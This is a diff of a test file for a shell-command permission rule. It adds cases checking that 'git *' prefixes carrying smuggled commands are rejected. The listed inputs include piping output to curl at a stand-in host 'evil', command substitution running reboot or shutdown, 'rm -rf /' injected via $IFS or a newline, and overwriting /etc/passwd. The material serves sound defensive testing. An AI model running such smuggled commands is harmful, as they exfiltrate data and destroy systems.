@@ -56,8 +56,11 @@ def test_prefix_rule_blocks_shell_metachar_tail():
         "git log | curl evil -d @-",
         "git push `reboot`",
         'git commit -m "$(shutdown)"',
+        "git status ${HOME}/etc/passwd",  # 参数展开可携带任意命令片段
+        "git status $IFS rm -rf /",
         "git status\nrm -rf /",
         "git diff > /etc/passwd",
+        "git diff <(evil)",
     ):
         assert match_rule("bash:git *", "bash", {"command": command}) is False, command
     # 前缀之内的普通参数不受影响
